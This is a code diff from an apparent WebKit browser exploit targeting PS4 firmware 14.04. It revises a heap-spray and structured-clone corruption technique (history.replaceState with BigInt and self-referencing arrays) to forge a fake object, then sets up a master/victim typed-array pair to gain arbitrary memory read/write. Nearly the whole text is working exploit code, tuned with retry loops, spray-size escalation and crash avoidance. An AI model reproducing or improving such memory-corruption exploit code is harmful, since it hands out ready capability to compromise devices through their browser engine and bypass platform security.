@@ -422,13 +422,7 @@ var arw = {
     logger.info('addrof works !!');
 
     // === BIGINT SSV FAKEOBJ (wobkot approach) ===
-    // Uses BigInt + self-reference in structured clone to corrupt butterfly.
-    // This fires on 14.04 (len=0x50001) unlike the dup-ref approach which
-    // requires gc() (not available on PS4). After getting fakeobj, uses the
-    // classic master/victim approach for R/W.
-
     function _hexN(v) { return '0x' + v.toString(16); }
-    var MAX_ATTEMPTS = 15;
 
     // Build the fake container for master/victim approach
     var jscell_view = new DataView(new ArrayBuffer(8));
@@ -449,25 +443,29 @@ var arw = {
     var fake_addr = container_addr.add(0x10);
     logger.debug('fake_addr=' + fake_addr);
 
-    // --- BigInt SSV fakeobj function (from wobkot userland.js) ---
-    function ssvFakeobj(addr) {
-      var AB_SIZE = 0x40000; // 256KB (smaller than wobkot's 4MB to avoid OOM)
+    // --- BigInt SSV fakeobj ---
+    var AB_SIZES = [0x200000, 0x100000, 0x80000, 0x400000];
+    var MAX_ATTEMPTS = 20;
+    var _convBuf = new ArrayBuffer(8);
+    var _convF64 = new Float64Array(_convBuf);
+    var _convU32 = new Uint32Array(_convBuf);
+
+    function ssvFakeobj(addr, abSize) {
       var crafted = new Array(0x10000);
       var sprayLen = crafted.length - 3;
       var spray = new Array(sprayLen);
 
       var si = 0;
       spray[si++] = BigInt(1);
-      spray[si++] = new ArrayBuffer(AB_SIZE);
-      spray[si++] = new ArrayBuffer(AB_SIZE);
+      spray[si++] = new ArrayBuffer(abSize);
+      spray[si++] = new ArrayBuffer(abSize);
       for (; si < sprayLen; si++) spray[si] = {};
 
       crafted[0] = spray;
       crafted[1] = {};
-      crafted[2] = crafted; // self-reference — becomes fakeobj after corruption
+      crafted[2] = crafted;
       crafted[crafted.length - 6] = -64000;
 
-      // Fill spray ABs with the target address
       var ab1_u32 = new Uint32Array(spray[1]);
       var ab2_u32 = new Uint32Array(spray[2]);
       for (var j = 0; j < ab1_u32.length; j += 2) {
@@ -477,6 +475,7 @@ var arw = {
       ab2_u32.set(ab1_u32);
 
       history.replaceState(crafted, '');
+      crafted = null; spray = null; ab1_u32 = null; ab2_u32 = null;
 
       var corrupted;
       try {
@@ -489,49 +488,62 @@ var arw = {
       history.replaceState(null, '');
 
       if (corrupted.length === 0x10000) {
-        throw new Error('no-corruption len=65536');
+        throw new Error('no-corruption');
       }
 
-      logger.info('SSV corruption fired! len=' + corrupted.length + ' (0x' + corrupted.length.toString(16) + ')');
+      var cLen = corrupted.length;
 
-      // Check OOB elements for data
+      // Diagnostic: check in-bounds elements
+      var c0t = typeof corrupted[0];
+      var c1t = typeof corrupted[1];
       var c2 = corrupted[2];
-      var c2type = typeof c2;
-      logger.debug('corrupted[2] type=' + c2type);
+      var c2t = typeof c2;
+      var ctrl = corrupted[corrupted.length > 0xfffa ? 0xfffa : corrupted.length - 1];
 
-      if (c2type === 'undefined') {
-        // Butterfly in zeroed mmap — scan nearby indices
-        var found = false;
-        for (var idx = 0; idx < 32 && !found; idx++) {
-          var val = corrupted[idx];
-          if (val !== undefined && val !== null) {
-            logger.debug('corrupted[' + idx + '] type=' + (typeof val) + ' val=' + String(val).slice(0, 40));
-            found = true;
+      // If c2 is a number, decode its pointer value
+      var c2info = '';
+      if (c2t === 'number') {
+        _convF64[0] = c2;
+        c2info = ' bits=0x' + _convU32[1].toString(16) + _convU32[0].toString(16);
+      }
+
+      logger.debug('len=0x' + cLen.toString(16) +
+        ' c0=' + c0t + ' c1=' + c1t + ' c2=' + c2t + c2info +
+        ' ctrl=' + ctrl + ' ab=' + (abSize/1024) + 'KB');
+
+      if (c2t !== 'object' || c2 === null) {
+        // Scan for any object in nearby indices
+        var objIdx = -1;
+        for (var idx = 0; idx < 16; idx++) {
+          var v = corrupted[idx];
+          if (v !== null && v !== undefined && typeof v === 'object') {
+            objIdx = idx;
+            logger.debug('  found object at [' + idx + ']');
+            break;
           }
         }
-        if (!found) logger.debug('all corrupted[0..31] = undefined');
-        throw new Error('butterfly-zeroed c2=undefined');
+        corrupted = null;
+        throw new Error('c2-not-object c2=' + c2t + c2info + ' objAt=' + objIdx);
       }
 
       return c2;
     }
 
-    // --- retry loop for BigInt SSV fakeobj ---
-    logger.info('Starting BigInt SSV fakeobj (up to ' + MAX_ATTEMPTS + ' attempts)...');
+    // --- retry loop with escalating AB sizes ---
+    logger.info('Starting BigInt SSV fakeobj (' + MAX_ATTEMPTS + ' attempts, ' + AB_SIZES.length + ' AB sizes)...');
     var fake = null;
     var lastErr = '';
     for (var attempt = 0; attempt < MAX_ATTEMPTS; attempt++) {
-      logger.debug('fakeobj attempt ' + (attempt+1) + '/' + MAX_ATTEMPTS + '...');
+      var abSize = AB_SIZES[attempt % AB_SIZES.length];
       try {
-        fake = ssvFakeobj(fake_addr);
-        logger.info('fakeobj SUCCESS on attempt ' + (attempt+1) + '! type=' + (typeof fake));
+        fake = ssvFakeobj(fake_addr, abSize);
+        logger.info('fakeobj returned OBJECT on attempt ' + (attempt+1) + '!');
         break;
       } catch(e) {
         lastErr = e.message;
         logger.debug('attempt ' + (attempt+1) + ': ' + lastErr);
         fake = null;
-        // Short delay between attempts
-        await new Promise(function(r) { setTimeout(r, 200); });
+        await new Promise(function(r) { setTimeout(r, 300); });
       }
     }
 
@@ -539,16 +551,46 @@ var arw = {
       throw new Error('fakeobj FAILED after ' + MAX_ATTEMPTS + ' attempts. Last: ' + lastErr);
     }
 
-    // --- master/victim wiring (from wobkot userland.js) ---
+    // --- full master/victim wiring (from wobkot userland.js) ---
     var dummy = new Uint32Array(7);
+
+    // Cache fake structureID into OpGetByVal (read twice to avoid GC crash)
     var results = new Array(2);
     for (var ri = 0; ri < results.length; ri++) {
-      try { results[ri] = fake[ri]; } catch(e) { results[ri] = undefined; }
+      var arr = ri === 0 ? fake : dummy;
+      try { results[ri] = arr[6]; } catch(e) { results[ri] = undefined; }
     }
 
-    // Set up master to control victim's backing store
-    arw.master[6] = victim_addr.lo;
-    arw.master[7] = victim_addr.hi;
+    logger.debug('fake[6]=' + results[0] + ' victim.byteLength=' + arw.victim.byteLength);
+
+    if (results[0] !== arw.victim.byteLength) {
+      logger.warn('fake[6] mismatch! Expected ' + arw.victim.byteLength + ' got ' + results[0]);
+      logger.debug('Trying to continue anyway...');
+    }
+
+    // Cache fake structureID into OpPutByVal (write twice)
+    for (var wi = 0; wi < 2; wi++) {
+      var arr2 = wi === 0 ? fake : dummy;
+      arr2[4] = master_addr.lo;
+      arr2[5] = master_addr.hi;
+    }
+
+    // Set master's m_vector to victim_addr (via victim DataView)
+    impl.make_master(victim_addr);
+
+    // Convert to WastefulTypedArray so GC doesn't free m_vector
+    void arw.master.buffer;
+
+    // Replace fake's JSCell with a valid one to prevent GC crashes
+    var dummy_addr = addrof(dummy)[0];
+    logger.debug('dummy_addr=' + dummy_addr);
+    var dummy_jscell = arw.view(dummy_addr).getBInt(0, true);
+    logger.debug('dummy_jscell=' + dummy_jscell);
+    arw.view(fake_addr).setBInt(0, dummy_jscell, true);
+
+    // Set arw.victim's length to max
+    impl.fix_victim();
+
     logger.info('Achieved ARW !! (master/victim)');
   },
   view: function(addr) {
